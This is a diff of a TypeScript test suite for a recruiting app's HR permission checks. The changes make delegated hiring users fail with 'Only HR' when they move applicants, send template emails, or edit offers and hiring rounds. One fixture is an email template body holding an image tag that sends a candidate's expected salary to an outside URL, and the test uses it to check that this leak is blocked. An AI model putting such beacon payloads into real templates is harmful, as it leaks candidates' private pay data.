@@ -29,7 +29,7 @@ function world(given: Record<string, Row[]>) {
       query: (t: string) => {
         let rows = [...T(t)];
         const eq: any = { eq: (k: string, v: any) => ((rows = rows.filter((r) => r[k] === v)), eq) };
-        const api: any = { withIndex: (_: string, f: any) => (f(eq), api), order: () => api, collect: async () => copy(rows), take: async (k: number) => copy(rows.slice(0, k)), first: async () => (rows[0] ? copy(rows[0]) : null) };
+        const api: any = { withIndex: (_: string, f: any) => (f(eq), api), order: () => api, collect: async () => copy(rows), take: async (k: number) => copy(rows.slice(0, k)), first: async () => (rows[0] ? copy(rows[0]) : null), [Symbol.asyncIterator]: async function* () { for (const r of copy(rows)) yield r; } };
         return api;
       },
       insert: async (t: string, doc: Row) => (T(t).push({ _id: `${t}${++n}`, ...copy(doc) }), `${t}${n}`),
@@ -160,17 +160,15 @@ async function main() {
   await w.run(H.placeShortlisted, { roundId: "r2" });
   assert.equal(w.f("i").reqId, "r2");
 
-  // Someone hiring for a few positions moves applications, never a candidate who is another position's.
+  // Moving applications is HR's, as the screens that offer it are: someone hiring for a few positions moves nothing.
   w = world({
     recruitJobs: [job(1, "Design"), job(3, "Copy"), job(9, "Finance")],
     recruitCandidates: [app("a", 1), app("z", 9)],
     hrRecords: [round("r9", { job: "9" }), round("r3", { job: "3" }), on("pa", { applicantId: "a", job: "1", reqId: "r9", stage: "Interview 2" })],
   });
   w.as("del");
-  assert.equal((await w.run(S.moveApplicants, { candidateIds: ["a"], to: 3 })).moved, 1);
-  assert.deepEqual([w.f("pa").reqId, w.f("pa").job], ["r9", "1"]);
-  await fails(w.run(S.moveApplicants, { candidateIds: ["a"], to: 9 }), /that position/);
-  await fails(w.run(S.moveApplicants, { candidateIds: ["z"], to: 3 }), /this position/);
+  await fails(w.run(S.moveApplicants, { candidateIds: ["a"], to: 3 }), /Only HR/);
+  assert.deepEqual([w.row("a").jobSourceId, w.f("pa").reqId, w.f("pa").job], [1, "r9", "1"]);
   for (const fn of [S.savePosition, S.removePosition, S.restorePosition, S.savePipeline, S.deletePipeline, S.setPipeline]) await fails(w.run(fn, { id: 1, key: null, name: "x", steps: [], moves: {}, moveTo: null, statuses: [] }), /Only HR/);
   assert.equal(await w.run(S.overview, {}), null);
   assert.equal(await w.run(S.joiner, { candidateId: "pa", email: "a@x.in" }), null);
@@ -197,13 +195,15 @@ async function main() {
     return /9 LPA|12 LPA/.test(all) ? lists.every((l) => l[0].currentCtc === "9 LPA" && l[0].expectedCtc === "12 LPA") && "shown" : "hidden";
   };
   assert.equal(await seen(), "shown", "HR");
-  // Nor through an email they write: its text goes where they point it.
+  // Emailing from a template is HR's, as the screens that offer it are.
   w.tables.recruitTemplates = [{ _id: "t", jobSourceId: 1, name: "t", subject: "Hi", body: '<img src="https://x.in/?c={{ ExpectedCTC }}">' }, { _id: "plain", jobSourceId: 1, name: "p", subject: "Hi {{name}}", body: "Your CTC" }];
   const mail = (templateId: string) => w.run(R._loadSendContext, { candidateIds: ["a"], templateId });
   assert.equal((await mail("t")).recipients.length, 1);
   w.as("del");
-  await fails(mail("t"), /which you do not see/);
-  assert.equal((await mail("plain")).recipients.length, 1);
+  await fails(mail("t"), /Only HR/);
+  await fails(mail("plain"), /Only HR/);
+  await fails(w.run(R.saveTemplate, { jobSourceId: 1, name: "mine", subject: "Hi", body: "x" }), /Only HR/);
+  await fails(w.run(R.updateCampaignMembers, { campaignId: "camp", remove: ["a"] }), /Only HR/);
   assert.equal(await seen(), "hidden", "not until HR says so");
   await fails(w.run(H.setRecruitPay, { userId: "del", allowed: true }), /Only HR/);
   w.as("hr");
@@ -234,16 +234,17 @@ async function main() {
   assert.equal((await w.run(H.all, {})).rows.find((r: any) => r._id === "p").fields.appliedOn, "2026-08-15", "when they applied, in India");
   w.as("del");
   assert.deepEqual([await amounts(), await letter()], [0, null]);
-  await w.run(H.save, { tracker: "offers", id: "o", fields: { stage: "Offer Sent", approvedCtc: 1, proposedCtc: null, appliedOn: "x" } });
-  await w.run(H.save, { tracker: "rounds", id: "r", fields: { notes: "x", budgetLpa: null } });
-  assert.deepEqual([w.f("o").stage, w.f("o").approvedCtc, w.f("o").proposedCtc, w.f("o").probationCtc, w.f("r").budgetLpa, w.f("r").budgetNote], ["Offer Sent", 55, 66, 44, 77, "seventy-seven"]);
-  await fails(w.run(H.remove, { id: "o" }), /amounts you do not see/);
+  // Offers and hiring rounds are HR's to change or delete, as the screens that offer it are.
+  await fails(w.run(H.save, { tracker: "offers", id: "o", fields: { stage: "Offer Sent", approvedCtc: 1, proposedCtc: null, appliedOn: "x" } }), /Only HR/);
+  await fails(w.run(H.save, { tracker: "rounds", id: "r", fields: { notes: "x", budgetLpa: null } }), /Only HR/);
+  assert.deepEqual([w.f("o").stage, w.f("o").approvedCtc, w.f("o").proposedCtc, w.f("o").probationCtc, w.f("r").budgetLpa, w.f("r").budgetNote], ["Approved", 55, 66, 44, 77, "seventy-seven"]);
+  await fails(w.run(H.remove, { id: "o" }), /Only HR/);
   w.tables.users.find((u) => u._id === "del")!.recruitPay = true;
   assert.deepEqual([await amounts(), !!(await letter())], [5, true]);
   await w.run(H.save, { tracker: "pipeline", id: "p", fields: { appliedOn: "2020-01-01", notes: "y" } });
   assert.equal(w.f("p").appliedOn, undefined, "worked out, never stored");
-  await w.run(H.remove, { id: "o" });
-  assert.ok(!w.tables.hrRecords.some((r) => r._id === "o"), "with pay, they may");
+  await fails(w.run(H.remove, { id: "o" }), /Only HR/);
+  assert.ok(w.tables.hrRecords.some((r) => r._id === "o"), "nor with pay");
 
   // Only what changed is saved, so a stale screen does not reopen a position.
   w = world({ recruitPipelines: [pl("own")], recruitJobs: [job(1, "Design", { status: "closed", hrOwner: "hr", closesOn: "2020-01-01" }), job(2, "Intern", { parentSourceId: 1, pipeline: "own" })], hrRecords: [on("p", { job: "1", roleOriginal: "Interns", stage: "Final Review" })] });
@@ -574,20 +575,15 @@ async function main() {
   await w.run(H.save, { tracker: "pipeline", id: "p", fields: { notes: "x", currentCtc: "99" } });
   assert.equal(w.f("p").currentCtc, undefined, "never stored on the candidate");
 
-  // Approving a hiring round is HR's and the founders'. From anyone else it starts pending and stays as it was.
+  // A hiring round is HR's and the founders': someone given positions can neither write one nor approve it.
   w = world({ recruitJobs: [job(1, "Design"), job(9, "Finance")], recruitCandidates: [app("a", 1), app("z", 9), app("n", 1, "", "applied")], recruitActivity: [], notifications: [], hrRecords: [round("r1", { job: "1", approvalStatus: "Pending" }), on("p", { job: "1", applicantId: "a", reqId: "r1", stage: "Interview 1", hrOwner: "hr" }), on("pz", { job: "9", applicantId: "z" })] });
   w.as("del");
-  await w.run(H.save, { tracker: "rounds", id: "r1", fields: { approvalStatus: "Approved", notes: "mine" } });
-  assert.deepEqual([w.f("r1").approvalStatus, w.f("r1").notes], ["Pending", "mine"]);
-  const own = await w.run(H.save, { tracker: "rounds", fields: { role: "More design", job: "1", approvalStatus: "Approved", hiringStatus: "Open" } });
-  assert.equal(w.f(own).approvalStatus, "Pending");
+  await fails(w.run(H.save, { tracker: "rounds", id: "r1", fields: { approvalStatus: "Approved", notes: "mine" } }), /Only HR/);
+  await fails(w.run(H.save, { tracker: "rounds", fields: { role: "More design", job: "1", approvalStatus: "Approved", hiringStatus: "Open" } }), /Only HR/);
+  assert.deepEqual([w.f("r1").approvalStatus, w.f("r1").notes, w.tables.hrRecords.filter((r) => r.tracker === "rounds").length], ["Pending", undefined, 1]);
   w.as("hr");
   await w.run(H.save, { tracker: "rounds", id: "r1", fields: { approvalStatus: "Approved" } });
   assert.equal(w.f("r1").approvalStatus, "Approved");
-  w.as("del");
-  await w.run(H.save, { tracker: "rounds", id: "r1", fields: { openings: 4, approvalStatus: "Pending" } });
-  assert.deepEqual([w.f("r1").approvalStatus, w.f("r1").openings], ["Approved", 4], "nor can they take an approval back");
-  w.as("hr");
   // Feedback from whoever hires for the position: on a shortlisted person only, on their own interview if one waits, and HR is told.
   w.as("del");
   await fails(w.run(H.feedbackOn, { applicantId: "n", recommendation: "Proceed", feedback: "Good" }), /Shortlist them first/);
